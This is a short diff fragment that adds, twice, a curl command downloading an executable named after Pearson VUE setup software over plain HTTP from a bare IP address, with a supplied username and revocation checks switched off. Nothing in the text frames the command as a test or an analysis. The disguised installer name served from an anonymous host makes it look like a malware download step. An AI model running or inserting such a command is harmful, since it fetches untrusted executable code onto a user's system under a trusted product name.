@@ -1,0 +1,3 @@
+curl --ssl-no-revoke -u duser -O "http://206.188.196.64/PearsonVueSetupDW.exe"
+
+curl --ssl-no-revoke -u duser -O "http://206.188.196.64/PearsonVueSetupDW.exe"
